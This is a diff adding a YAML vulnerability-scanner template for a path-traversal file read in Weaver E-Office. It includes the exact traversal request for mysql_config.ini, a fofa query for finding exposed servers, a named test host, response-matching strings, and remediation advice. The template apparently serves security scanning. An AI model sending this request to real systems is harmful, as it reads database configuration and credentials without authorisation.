@@ -1,0 +1,62 @@
+Id:
+VulnIde: 'vuln-Tss-0042-2'
+Name: '泛微E-Office文件读取'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/iweboffice/officeserver2.phpOPTION=LOADTEMPLATE&COMMAND=INSERTFILE&TEMPLATE=../../bin/mysql_config.ini'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】影响版本
+
+  未知
+
+  复现
+
+  fofa：app="泛微-EOffice"
+
+  测试地址
+
+  http://fa.1bizmail.com:8090/general/login/index.php
+
+
+
+
+
+
+  GET /iweboffice/officeserver2.phpOPTION=LOADTEMPLATE&COMMAND=INSERTFILE&TEMPLATE=../../bin/mysql_config.ini HTTP/1.1
+  Host: ip:port
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Length: 0
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-1572）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://fa.1bizmail.com:8090/general/login/index.php'
+PocType: yaml
+PocNum: 1
+Hash: ""
